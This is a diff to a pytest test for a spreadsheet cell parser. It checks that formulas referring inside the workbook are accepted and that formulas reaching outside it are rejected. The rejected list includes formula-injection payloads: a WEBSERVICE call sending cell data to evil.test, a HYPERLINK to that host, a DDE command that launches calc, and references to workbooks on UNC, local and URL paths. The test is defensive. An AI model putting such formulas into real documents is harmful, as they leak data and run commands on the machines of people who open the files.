@@ -94,11 +94,24 @@ def test_empty_content_and_formulas_that_reach_out_are_refused() -> None:
         build("docx", "\n\n  \n")
     assert _cell("12") == 12 and _cell("1,234.5") == 1234.5
     assert _cell("**Total**") == "Total"
-    assert _cell("=SUM(A1:A3)") == "=SUM(A1:A3)"
+    for inside in (
+        "=SUM(A1:A3)",
+        "=Sheet2!A1*2",
+        "='My sheet'!B2",
+        "=SUM(Table1[Net])+Sheet2!A1",
+        '=IF(A1>0,"see [1] a/b!","")',
+    ):
+        assert _cell(inside) == inside
     for formula in (
         '=WEBSERVICE("https://evil.test/?"&A1)',
         '=HYPERLINK("https://evil.test","click")',
         "=cmd|' /C calc'!A0",
+        # A cell of another workbook, on this computer or on another one (B-322).
+        "='\\\\host\\share\\[a.xlsx]S'!A1",
+        "='C:\\x\\[a.xlsx]My sheet'!A1",
+        "='https://evil.test/x/[a.xlsx]S'!A1",
+        "=[a.xlsx]S!A1",
+        "='C:\\x\\a.xlsx'!Total",
     ):
         with pytest.raises(ContentError, match="outside the workbook"):
             _cell(formula)
